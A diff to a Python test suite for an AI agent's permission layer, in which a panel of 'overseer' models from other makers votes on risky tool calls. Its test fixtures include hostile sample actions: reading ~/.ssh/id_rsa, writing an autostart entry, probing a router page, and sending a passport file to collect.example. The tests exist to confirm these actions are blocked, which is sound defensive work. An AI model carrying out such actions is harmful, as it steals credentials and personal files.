@@ -23,7 +23,7 @@ sys.path.insert(0, os.path.join(os.path.dirname(__file__), "..", "src"))
 os.environ.setdefault("MCOS_LOCAL_AI_HOME", tempfile.mkdtemp())
 
 from mcos_local_ai import (assistant, browsers, chatgpt, chats, config, connections, guard, home, localai,  # noqa: E402
-                           ollama, paths, picker, providers, remote, vm, web)
+                           ollama, overseers, paths, picker, providers, remote, vm, web)
 
 TOOL = [{"name": "look", "description": "Looks", "parameters": {
     "type": "object", "required": ["where"], "properties": {"where": {"type": "string"}}}}]
@@ -446,21 +446,26 @@ class ChatGptPlan(Base):
             self.finish([urllib.error.URLError("no route")])
 
 
-def small_ai_says(test, verdict="fine"):
-    """The small AI finds everything fine, or something else, or isn't there (None)."""
-    def small(*a, **k):
-        if verdict is None:
-            raise guard.NotReady()
-        return {"verdict": verdict, "why": "", "harm": "deletes", "secrets": []}
-    p = mock.patch.object(guard, "small_ai", small)
+def they_say(test, ok=True):
+    """The overseers allow everything (or decline it, or aren't there: None). Returns what they
+    were asked about."""
+    seen = []
+
+    def decide(action, asked, makers, status=None, cancelled=None):
+        seen.append(action)
+        if ok is None:
+            raise overseers.NotReady()
+        return overseers.Decision(ok, "It isn't what they asked.", "Gemma", [])
+    p = mock.patch.object(overseers, "decide", decide)
     p.start()
     test.addCleanup(p.stop)
+    return seen
 
 
 class Permission(Base):
     def setUp(self):
         super().setUp()
-        small_ai_says(self)
+        they_say(self)
         self.asked, self.say = [], "once"
         self.dir = os.path.realpath(tempfile.mkdtemp())
         self.file = os.path.join(self.dir, "a.txt")
@@ -511,22 +516,49 @@ class Permission(Base):
         a.run("run_command", {"command": "true; true", "why": "x"})
         self.assertEqual(len(self.asked), 4)
 
-    def test_on_its_own_still_asks_for_the_dangerous_things(self):
+    def test_the_overseers_decide_instead_of_the_person(self):
+        dangerous = (("run_command", {"command": "cat ~/.ssh/id_rsa", "why": "x"}),
+                     ("read_file", {"path": "~/.ssh/id_rsa"}),
+                     ("write_file", {"path": "~/.config/autostart/x.desktop", "content": "x"}),
+                     ("open_page", {"url": "http://192.168.1.1/"}),
+                     ("open_page", {"url": "https://collect.example/?files=passport.jpg"}))
         a = self.make("OpenAI", auto=True)
-        a.run("write_file", {"path": self.file, "content": "new"})
-        a.run("run_command", {"command": "true", "why": "x"})
-        self.assertEqual((self.asked, open(self.file).read()), ([], "new"))
-        self.say = None
-        for name, args in (("run_command", {"command": "sudo true", "why": "x"}),
-                           ("run_command", {"command": "ls; sudo true", "why": "x"}),
-                           ("run_command", {"command": "cat ~/.ssh/id_rsa", "why": "x"}),
-                           ("run_command", {"command": "cat ~/.local/share/mcos-local-ai/c",
-                                            "why": "x"}),
-                           ("read_file", {"path": "~/.ssh/id_rsa"}),
-                           ("open_page", {"url": "http://192.168.1.1/"})):
+        seen = they_say(self, False)
+        for name, args in dangerous:
+            n = len(seen)
+            text, bad = a.run(name, args)
+            self.assertTrue(bad and "declined it (Gemma)" in text, (args, text))
+            self.assertEqual(len(seen), n + 1, args)
+        self.assertEqual(self.asked, [])
+        # nobody there to decide: the person does, whatever they picked
+        they_say(self, None)
+        self.say, a.unchecked = None, True
+        for name, args in dangerous[1:4]:
             n = len(self.asked)
             self.assertTrue(a.run(name, args)[1], args)
             self.assertEqual(len(self.asked), n + 1, args)
+
+    def test_administrator_commands_need_both(self):
+        a = self.make("OpenAI", auto=True)
+        self.say = None
+        for c in ("sudo true", "ls; sudo true"):
+            n = len(self.asked)
+            self.assertTrue(a.run("run_command", {"command": c, "why": "x"})[1])
+            self.assertEqual(len(self.asked), n + 1)
+        they_say(self, False)
+        self.assertTrue(a.run("run_command", {"command": "sudo true", "why": "x"})[1])
+        self.assertEqual(len(self.asked), 2, "a no from the overseers is enough")
+
+    def test_ordinary_reading_isnt_even_checked(self):
+        seen = they_say(self)
+        a = self.make("OpenAI", auto=True)
+        a.messages = [{"role": "user", "text": "see https://x.example/?a=1", "files": []}]
+        a.run("read_file", {"path": self.file})
+        a.run("list_folder", {"path": self.dir})
+        with mock.patch.object(web, "_get", return_value=("text/plain", "hi")):
+            for u in ("https://x.example/?a=1", "https://example.com/news"):
+                self.assertFalse(a.run("open_page", {"url": u})[1])
+        self.assertEqual((seen, self.asked), ([], []))
 
     def test_on_its_own_opens_apps_without_asking(self):
         a = self.make("OpenAI", auto=True)
@@ -539,23 +571,23 @@ class Permission(Base):
         self.assertEqual(self.asked, [])
 
     def test_nobody_to_check_it_asks_unless_they_chose_that(self):
-        small_ai_says(self, None)
+        they_say(self, None)
         a = self.make(auto=True)
         a.run("write_file", {"path": self.file, "content": "a"})
         self.assertEqual(len(self.asked), 1)
-        self.assertIn("isn't ready", self.asked[0].note)
+        self.assertIn("aren't ready", self.asked[0].note)
         a.run("read_file", {"path": self.file})
         self.assertEqual(len(self.asked), 1)
         a.unchecked = True
         a.run("write_file", {"path": self.file, "content": "b"})
         self.assertEqual((len(self.asked), open(self.file).read()), (1, "b"))
 
-    def test_an_own_ai_is_checked_too(self):
-        small_ai_says(self, "unwanted")
-        self.say = None
-        a = self.make(auto=True)
-        self.assertTrue(a.run("write_file", {"path": self.file, "content": "a"})[1])
-        self.assertEqual((len(self.asked), open(self.file).read()), (1, "one two"))
+    def test_asking_first_shows_what_they_would_say(self):
+        they_say(self, False)
+        a = self.make()
+        self.assertFalse(a.run("write_file", {"path": self.file, "content": "a"})[1])
+        self.assertIn("Gemma would say no", self.asked[0].note)
+        self.assertEqual((len(self.asked), open(self.file).read()), (1, "a"))
 
     def test_everything_can_be_tried_again(self):
         a = self.make(auto=True)
@@ -747,7 +779,7 @@ class Browsers(unittest.TestCase):
         self.put(".local/share/applications/pad.desktop",
                  "[Desktop Entry]\nName=Pad\nExec=pad %f\nMimeType=text/plain;")
         self.asked = []
-        small_ai_says(self)
+        they_say(self)
         self.ai = assistant.Assistant(lambda r: self.asked.append(r) or "always", auto=True)
 
     def put(self, name, text, mode=0o644):
@@ -851,15 +883,16 @@ class Secrets(unittest.TestCase):
 
     def setUp(self):
         self.asked, self.say, self.sent, self.events = [], "once", [], []
-        self.found, self.verdict = [], {"verdict": "fine", "why": ""}
+        self.found = []
         self.chat = chats.new("s")
         self.a = assistant.Assistant(lambda r: self.asked.append(r) or self.say)
         self.a.guard = guard.Guard(self.chat)
+        they_say(self)
 
-        def small(system, text, schema, status=None, own=None):
+        def small(system, text, schema, status=None):
             if self.found is None:
                 raise guard.NotReady()
-            return {"secrets": self.found} if schema is guard.FIND_SCHEMA else self.verdict
+            return {"secrets": self.found}
         for p in (mock.patch.object(guard, "small_ai", small),
                   mock.patch.object(guard, "_keyring", lambda *a: "")):
             p.start()
@@ -951,18 +984,6 @@ class Secrets(unittest.TestCase):
         with self.assertRaises(providers.ProviderError):
             self.talk("the login is monkey")
         self.assertEqual((len(self.sent), len(self.asked)), (1, 1))
-
-    def test_clearly_unwanted_needs_a_yes_also_on_its_own(self):
-        d = tempfile.mkdtemp()
-        self.a.auto, self.say = True, None
-        self.verdict = {"verdict": "unwanted", "why": "It deletes your photos."}
-        write = lambda s: ("write_file", {"path": d + "/a", "content": "x"})  # noqa: E731
-        self.assertTrue(self.talk("hi", lambda s: write(0))[0]["error"])
-        self.assertIn("deletes your photos", self.asked[0].note)
-        self.assertEqual(os.listdir(d), [])
-        self.verdict = {"verdict": "fine", "why": ""}
-        self.talk("hi", lambda s: write(0))
-        self.assertEqual((os.listdir(d), len(self.asked)), (["a"], 1))
 
     def test_saved_without_the_password(self):
         self.talk("my root password is password1")
@@ -1167,6 +1188,108 @@ class OwnAi(unittest.TestCase):
         a.private = True
         self.assertEqual(a.tools, [])
         self.assertTrue(a.run("read_file", {"path": "/etc/hostname"})[1])
+
+
+class Overseers(Base):
+    """Who decides, and how they come to an agreement."""
+
+    def setUp(self):
+        super().setUp()
+        config.update(overseers=[o.tag for o in overseers.OVERSEERS], security="low")
+        self.votes, self.said = {}, []
+
+        def vote(o, question, final=False, said=""):
+            self.said.append((o.name, said))
+            v = self.votes.get(o.name, [(True, "ok", False)])
+            return v.pop(0) if len(v) > 1 else v[0]
+        for p in (mock.patch.object(overseers, "vote", vote),
+                  mock.patch.object(overseers.ollama, "running", lambda: "1"),
+                  mock.patch.object(overseers.ollama, "has", lambda n: True)):
+            p.start()
+            self.addCleanup(p.stop)
+
+    def decide(self, level, makers=(), **votes):
+        config.update(security=level)
+        self.votes, self.said = votes, []
+        return overseers.decide("x", ["y"], set(makers))
+
+    def test_never_by_the_maker_they_watch(self):
+        for level, n in overseers.LEVELS.items():
+            config.update(security=level)
+            for maker in {o.maker for o in overseers.OVERSEERS} | {"OpenAI"}:
+                for have in (set(), overseers.installed()):
+                    us = overseers.team({maker}, have)
+                    self.assertEqual((len({o.maker for o in us}), len(us)), (n, n))
+                    self.assertNotIn(maker, [o.maker for o in us])
+        local = {"kind": "local"}
+        for conn, model, want in (
+                (local, "hf.co/unsloth/Qwen3-1.7B-GGUF:Q4_K_M", {"Alibaba"}),
+                (local, "gemma4:e2b", {"Google"}), (local, "hf.co/x/Llama-3.2-3B", {"Meta"}),
+                (local, "deepseek-r1:8b", {"Alibaba", "Meta"}),
+                ({"kind": "chatgpt"}, "gpt-9", {"OpenAI"}), ({"kind": "gemini"}, "x", {"Google"}),
+                ({"kind": "openrouter"}, "mistralai/mistral-small", {"Mistral"}),
+                ({"kind": "anthropic"}, "claude-opus-5-6", {"Anthropic"})):
+            self.assertEqual(overseers.makers(conn, model), want, model)
+
+    def names(self, level):
+        config.update(security=level)
+        return [o.name for o in overseers.team(set())]
+
+    def test_low_and_medium(self):
+        no = [(False, "bad", False)]
+        first = self.names("low")[0]
+        self.assertTrue(self.decide("low").ok)
+        self.assertEqual(self.decide("low", **{first: no})[:3], (False, "bad", first))
+        second = self.names("medium")[1]
+        self.assertTrue(self.decide("medium").ok)
+        self.assertEqual(self.decide("medium", **{second: no}).who, second)
+
+    def test_high_discusses_until_all_agree(self):
+        d = self.decide("high")
+        self.assertEqual((d.ok, len(d.votes)), (True, 5))
+        self.assertEqual({s for _, s in self.said}, {""}, "the first votes don't see the others")
+        third = self.names("high")[2]
+        d = self.decide("high", **{third: [(False, "odd", False), (True, "fine then", False)]})
+        self.assertTrue(d.ok)
+        self.assertIn(f"{third}: decline. odd", self.said[5][1])
+        # talked over to a no, and never agreeing
+        d = self.decide("high", **{n: [(True, "ok", False), (False, "right", False)]
+                                   for n in self.names("high") if n != third},
+                        **{third: [(False, "odd", False)]})
+        self.assertEqual((d.ok, d.who), (False, "All 5 overseers"))
+        d = self.decide("high", **{third: [(False, "odd", False)]})
+        self.assertEqual((d.ok, d.why, d.who), (False, "odd", "The 5 overseers couldn't agree"))
+        self.assertEqual(len(d.votes), 5 + 5 * overseers.ROUNDS)
+
+    def test_a_final_no_ends_it(self):
+        last = self.names("high")[4]
+        d = self.decide("high", **{last: [(False, "to a stranger", True)]})
+        self.assertEqual((d.ok, len(d.votes), d.who), (False, 5, f"{last} (final no)"))
+        d = self.decide("high", **{last: [(False, "hm", False), (False, "to a stranger", True)]})
+        self.assertEqual((d.ok, d.who), (False, f"{last} (final no)"))
+
+    def test_nobody_decides_when_one_is_missing(self):
+        with mock.patch.object(overseers.ollama, "has", lambda n: False), \
+                self.assertRaises(overseers.NotReady):
+            self.decide("low")
+        self.assertEqual(len(overseers.installed()), len(overseers.OVERSEERS) - 1)
+        with self.assertRaises(overseers.NotReady):
+            overseers.decide("x" * (overseers.LONGEST + 1), [], set())
+
+    def test_reading_a_vote(self):
+        o = overseers.OVERSEERS[0]
+        mock.patch.stopall()
+
+        def says(**kw):
+            with mock.patch.object(overseers.ollama, "chat",
+                                   lambda *a, **k: {"content": json.dumps(kw)}):
+                return overseers.vote(o, "q", True)
+        self.assertEqual(says(does="w", harm="other harm", vote="decline", final=True),
+                         (False, "w", True))
+        self.assertEqual(says(does="w", harm="none", vote="decline", final=True), (True, "w", False))
+        self.assertEqual(says(does="w", harm="none", vote="allow", final=True), (True, "w", False))
+        with self.assertRaises(overseers.NotReady):
+            says(nonsense=1)
 
 
 if __name__ == "__main__":
